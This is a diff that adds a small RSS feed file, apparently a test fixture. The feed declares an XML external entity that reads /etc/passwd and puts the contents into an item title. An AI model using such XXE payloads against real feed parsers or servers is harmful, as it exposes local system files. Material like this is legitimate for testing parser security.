@@ -1,0 +1,5 @@
+<?xml version="1.0"?>
+<!DOCTYPE rss [ <!ENTITY secret SYSTEM "file:///etc/passwd"> ]>
+<rss version="2.0"><channel><title>XXE</title>
+<item><title>&secret;</title><link>https://xxe.example.org/1</link></item>
+</channel></rss>
